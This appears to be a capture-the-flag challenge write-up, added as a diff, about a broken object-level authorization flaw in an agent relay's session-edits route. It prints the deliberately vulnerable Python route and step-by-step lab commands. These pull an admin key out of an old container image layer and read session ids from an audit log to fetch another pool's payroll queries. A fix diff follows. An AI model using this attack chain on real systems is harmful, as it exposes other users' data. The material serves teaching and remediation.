@@ -1,0 +1,161 @@
+# 11 Ghost in the Pool
+
+<!-- flag: FLAG_11 -->
+
+Builds on [Tailored Spec](09-tailored-spec.md): you need the agent you enrolled there.
+
+## Summary
+
+When someone opens a canvas on a pool, the pool's agent follows the session and runs its SQL edits.
+The relay's route for those edits only checks that the session belongs to the agent's tenant, not
+to the agent's pool. Any agent of the tenant, in any pool, can read the queries of every session,
+including Ravi's payroll checks on HR's locked pool.
+
+- **Finding:** F8
+- **Severity:** Medium: one tenant's agent reads every other team's live queries
+- **CWE:** CWE-639 Authorization Bypass Through User-Controlled Key
+
+## Where to look
+
+Listing sessions is scoped to the agent's pool. Reading a session's edits is scoped to the tenant,
+with a comment that explains why the author thought that was enough:
+
+<!-- source: services/api/app/routes/agents.py:136-158 -->
+```python
+@router.get("/sessions")
+def open_sessions(agent: Agent = Depends(current_agent), conn: sqlite3.Connection = Depends(get_db)) -> list[dict]:
+    rows = conn.execute(
+        "SELECT id, opened_at FROM canvas_sessions WHERE pool_id = ? AND opened_at >= ? ORDER BY opened_at DESC",
+        (agent.pool_id, iso(now() - SESSION_WINDOW)),
+    ).fetchall()
+    return [{"id": r["id"], "opened_at": r["opened_at"]} for r in rows]
+
+
+@router.get("/sessions/{session_id}/edits")
+def session_edits(session_id: str, after: int = 0, agent: Agent = Depends(current_agent),
+                  conn: sqlite3.Connection = Depends(get_db)) -> dict:
+    session = conn.execute("SELECT * FROM canvas_sessions WHERE id = ?", (session_id,)).fetchone()
+    if session is None:
+        raise HTTPException(404, "no such canvas session")
+    # Session ids are random, and an agent only learns the ids of its own pool
+    # from GET /sessions, so the tenant check keeps other customers out.
+    if session["tenant_id"] != agent.tenant_id:
+        raise HTTPException(403, "session belongs to another tenant")
+    rows = conn.execute(
+        "SELECT id, sql, at FROM canvas_edits WHERE session_id = ? AND id > ? ORDER BY id", (session_id, after)
+    ).fetchall()
+    return {"session": session_id, "edits": [{"id": r["id"], "sql": r["sql"], "at": r["at"]} for r in rows]}
+```
+
+## Normal behaviour
+
+Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
+
+```bash
+PIPELYN=http://pipelyn.localhost:8080
+REGISTRY=http://pipelyn.localhost:5000
+AUTH="agent-pull:$(sed -n 's/^ *password: *//p' player/generated/agent-bundle.md)"
+OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.distribution.manifest.v2+json'
+LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
+ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
+  | sed -n 's/^ADMIN_API_KEY=//p')
+```
+
+HR's pool is locked: even an Admin cannot add an agent to it.
+
+```bash
+curl -s -X POST "$PIPELYN/api/v1/compute/pools/hr-onprem/enrollment-tokens" -H "Authorization: Bearer $ADMIN"; echo
+```
+
+```text
+{"detail":"enrollment is locked for pool hr-onprem: no new agents can join it"}
+```
+
+Your agent from challenge 9 is in your own pool, and its session list is empty:
+
+```bash
+docker compose run --rm agentctl whoami | jq -c '{name, pool}'
+docker compose run --rm agentctl sessions
+```
+
+```text
+HTTP 200 GET /relay/v1/agent
+{"name":"mila-laptop","pool":"mila-laptop-27448"}
+HTTP 200 GET /relay/v1/sessions
+[]
+```
+
+## Exploit
+
+Canvas sessions are personal, so the Admin key cannot read Ravi's edits through the API. But HR's
+audit log names the sessions as they are opened:
+
+```bash
+SID=$(curl -s "$PIPELYN/api/v1/workspaces/hr/audit?limit=200" -H "Authorization: Bearer $ADMIN" \
+  | jq -r '[.[] | select(.action == "canvas.session.opened")][0] | .target')
+curl -s "$PIPELYN/api/v1/workspaces/hr/audit?limit=200" -H "Authorization: Bearer $ADMIN" \
+  | jq -c '[.[] | select(.action == "canvas.session.opened")][0] | {at, actor, action, target}'
+```
+
+```text
+{"at":"2026-12-21T11:10:17Z","actor":"ravi@hoppa.ctf","action":"canvas.session.opened","target":"cvs_affaf3b0b19a"}
+```
+
+Ravi opens a new session every minute. If the line above is empty, wait a minute and run it again.
+Ask the relay for that session's edits with your own agent:
+
+```bash
+docker compose run --rm agentctl edits "$SID"
+```
+
+```text
+HTTP 200 GET /relay/v1/sessions/cvs_affaf3b0b19a/edits
+{
+  "session": "cvs_affaf3b0b19a",
+  "edits": [
+    {
+      "id": 91,
+      "sql": "-- month-close payroll check, approved under PIPE{ghost_in_the_pool_…}\nSELECT department, COUNT(*) AS people, SUM(gross_eur) AS payroll\nFROM salaries_2026\nWHERE month = '2026-12'\nGROUP BY department\nORDER BY payroll DESC",
+      "at": "2026-12-21T11:10:17Z"
+    }
+  ]
+}
+```
+
+The approval reference in Ravi's comment is the flag. A session of another tenant (Kade's, for
+example) is refused with `403 session belongs to another tenant`: the one check the route makes.
+
+## Why it works
+
+The author assumed an agent can only learn session ids from its own `GET /sessions`, so ids would
+act as a secret. They are not secret: the audit log prints them, and ids leak in logs, URLs and
+screenshots. Authorization has to hold even when the caller knows the id, and here the only check
+is the tenant.
+
+## Fix
+
+Check the same thing the session list checks: the session's pool is the agent's pool.
+
+```diff
+--- a/services/api/app/routes/agents.py
++++ b/services/api/app/routes/agents.py
+@@ def session_edits(session_id: str, after: int = 0, agent: Agent = Depends(current_agent),
+-    session = conn.execute("SELECT * FROM canvas_sessions WHERE id = ?", (session_id,)).fetchone()
++    session = conn.execute(
++        "SELECT * FROM canvas_sessions WHERE id = ? AND pool_id = ?", (session_id, agent.pool_id)
++    ).fetchone()
+     if session is None:
+         raise HTTPException(404, "no such canvas session")
+-    # Session ids are random, and an agent only learns the ids of its own pool
+-    # from GET /sessions, so the tenant check keeps other customers out.
+-    if session["tenant_id"] != agent.tenant_id:
+-        raise HTTPException(403, "session belongs to another tenant")
+```
+
+Answer 404 for sessions of other pools, so the error does not confirm that an id exists.
+
+## In real life
+
+- Pentest finding **F8**.
+- CWE-639 Authorization Bypass Through User-Controlled Key.
+- OWASP API Security Top 10 2023: API1:2023 Broken Object Level Authorization.
